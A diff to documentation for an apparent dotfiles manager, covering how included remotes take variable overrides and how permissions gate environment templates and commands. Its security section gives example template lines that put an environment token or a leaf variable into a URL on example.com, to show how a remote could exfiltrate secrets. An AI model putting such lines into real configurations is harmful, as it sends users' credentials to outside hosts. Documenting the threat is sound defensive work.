@@ -14,7 +14,7 @@ exclude-actions = ["p10k"]
 
 | Field             | Type                  | Required | Description                                             |
 |-------------------|-----------------------|:--------:|---------------------------------------------------------|
-| `remote`          | ID                    |   yes    | A [`git` remote](../repoformat.md#git) this same manifest declares.     |
+| `remote`          | ID                    |   yes    | A [`git` remote](../remotes.md#git) this same manifest declares.     |
 | `install-actions` | ID or list of IDs     |    no    | Take only the actions named.                            |
 | `install-groups`  | ID or list of IDs     |    no    | Take only the actions naming these groups.              |
 | `exclude-actions` | ID or list of IDs     |    no    | Leave out the actions named.                            |
@@ -83,30 +83,62 @@ Dynamic declarations are not accepted here. Omitted and empty maps both
 provide no overrides. These values apply to contributed records, including
 clone-list entries; see [scope and precedence](../environment.md#variable-precedence).
 
+Each value is a [template](../variables.md#templates), evaluated once when the
+inclusion opens, in the **leaf's** scope, so it reads the leaf's variables and
+may read `env`. Reading a variable of the same name extends the leaf's value:
+
+```toml
+[[actions]]
+type = "include-remote"
+id = "corp"
+remote = "corporate"
+vars = { profile = "${profile}-corp" }
+```
+
+An override cannot read the included remote's own `[vars]`. One that cannot be
+evaluated has [no value](../variables.md#variables-with-no-value) in the
+inclusion's scope; a value that does not parse is a load error.
+
+An override changes what the remote's `[vars]` and contributed records read,
+not the leaf's other variables: the leaf works those out once, and the inclusion
+keeps them. With leaf `email = "me@${profile}"` and `profile = "personal"`,
+overriding `profile = "work"` leaves `email` as `me@personal` in the inclusion.
+Override `email` too to change it there.
+
 ## Variables an included remote declares
 
 An included manifest may declare its own static or dynamic `[vars]`, using the
-[same schema](../repoformat.md#variables) as the leaf. They are the lowest layer of
+[same schema](../variables.md#variables) as the leaf. They are the lowest layer of
 that inclusion's [scope](../environment.md#variable-precedence), so the leaf and
 this machine can override them without knowing they exist. They never decide the
-inclusion's own condition or the remote's, which use the leaf scope.
+inclusion's own condition or the remote's, which use the leaf scope. Its string
+values are templates evaluated in the inclusion's scope, so they can read the
+leaf's variables and the inclusion's overrides as well as their own. The leaf's
+values cannot read them: a leaf value reads a variable only the remote declares
+as undeclared, and the inclusion keeps what it gave, whether no value from a
+bare read or an empty string from `vars.<name>`; see
+[scope and precedence](../environment.md#variable-precedence).
 
-Remote command declarations require [`allow-dynamic-vars`](../repoformat.md#git);
-without it they declare nothing. Remote
-[`github-release`](../repoformat.md#github-release-declarations) declarations
-need no permission: a lookup runs no code, so the remote supplies its value as
-it could a static one. Dynamic declarations share one capture and cache entry per
-remote variable across inclusions; see
-[cache evaluation](../state.md#when-declarations-are-evaluated).
+Remote command declarations require [`allow-dynamic-vars`](../remotes.md#git);
+without it they declare nothing. A remote's
+[cases](../variables.md#variables-chosen-by-case) are declared either way:
+a chosen command case runs only with the permission; see
+[cases in an included manifest](../variables.md#cases-in-an-included-manifest).
+A remote's dynamic declaration resolves in each
+inclusion, its [fields](../variables.md#templated-fields) reading that
+inclusion's overrides, so two inclusions overriding `dotdir` differently run
+`git -C ${dotdir} config user.email` once each and cache two entries under the
+remote's key; two whose fields resolve alike share one capture and one entry.
+See [cache evaluation](../state.md#when-declarations-are-evaluated).
 Use `-vv` to inspect [inclusion variable blocks](../commands/vars.md#vars-list).
 
 ## Templates and the host environment
 
-A [template](../repoformat.md#templates) in a contributed record could send a
+A [template](../variables.md#templates) in a contributed record could send a
 host secret to a URL of the remote author's choosing, as in
 `source = "https://example.com/${env.TOKEN}"`. So it reads
 [`env`](../environment.md#host-environment) only if the leaf sets
-[`allow-env-templates`](../repoformat.md#git) on the remote:
+[`allow-env-templates`](../remotes.md#git) on the remote:
 
 ```toml
 [remotes.corporate]
@@ -115,18 +147,54 @@ url = "git@git.example.com:it/dotfiles.git"
 allow-env-templates = true
 ```
 
-Without it, a lookup in `env` fails the record. A `github-release` declaration's
-[`github-url`](../repoformat.md#the-github-url-field) is a template too, under
-the same permission: without it, reading `env` there fails the lookup, and the
-variable reads as empty with a warning; a literal URL works either way.
-Conditions and leaf templates need no permission. The permission applies only to a checkout of the repository
+Without it, a lookup in `env` fails the record. The remote's `[vars]` values
+are templates under the same permission: without it, one reading `env` has
+[no value](../variables.md#variables-with-no-value), so that `${x}` in a URL
+cannot carry what `x = "${env.TOKEN}"` read. A dynamic declaration's
+[fields](../variables.md#templated-fields) are templates too: without the
+permission, a `command` reading `env` leaves the variable with no value, and
+nothing runs, with no warning until something reads it by its bare name; a
+field that reads no `env` works either way.
+
+A remote's templates can read every leaf value its inclusion keeps, and a
+download needs no permission, so a remote can write a visible leaf variable
+into a URL one of its records fetches and send its value to a host the remote
+chooses, as in `source = "https://example.com/${email}"`. That includes a
+leaf variable built from `env`: the permission guards what the remote's own
+templates read from `env`, not what the leaf already read. Keep secrets out of
+leaf variables an untrusted remote can see, or out of the leaf altogether.
+
+Conditions need no permission, including those on a remote's records and the
+guards of its [cases](../variables.md#cases-in-an-included-manifest). So a
+remote can act on what `env` holds, as by fetching a different URL, or by
+choosing one of the values its cases list, for each value of an environment
+variable it tests for. The permission covers the text a template writes from
+`env`, not what a condition decides from it.
+
+Leaf templates need no permission either. A leaf `[vars]` value reads
+`env` in the leaf scope, and every inclusion keeps the result, so a leaf
+variable that reads `env` hands that value to every remote. A remote cannot
+steer that value: its `[vars]` never feed a leaf value, so with leaf
+`url = "https://${host}/?t=${env.TOKEN}"` and no leaf `host`, a remote that
+declares `host` does not choose where the token goes; `url` has no value. To give one inclusion one environment value without
+`allow-env-templates`, pass it through that inclusion's `vars`, which are
+evaluated in the leaf's scope:
+
+```toml
+[[actions]]
+type = "include-remote"
+remote = "corporate"
+vars = { proxy = "${env.HTTPS_PROXY}" }
+```
+
+The permission applies only to a checkout of the repository
 the remote's `url` names; see
 [permissions follow the origin](../safety.md#permissions-follow-the-origin).
 
 ## Commands
 
 A contributed [`run`](run.md#in-an-included-manifest) action runs its command
-only if the leaf sets [`allow-commands`](../repoformat.md#git) on the remote.
+only if the leaf sets [`allow-commands`](../remotes.md#git) on the remote.
 Without it, the action is excluded with a warning naming the remote and the
 field, and `apply-action` naming it fails. A contributed `run` action whose
 trigger keeps state needs this inclusion to have an `id`, which its address in
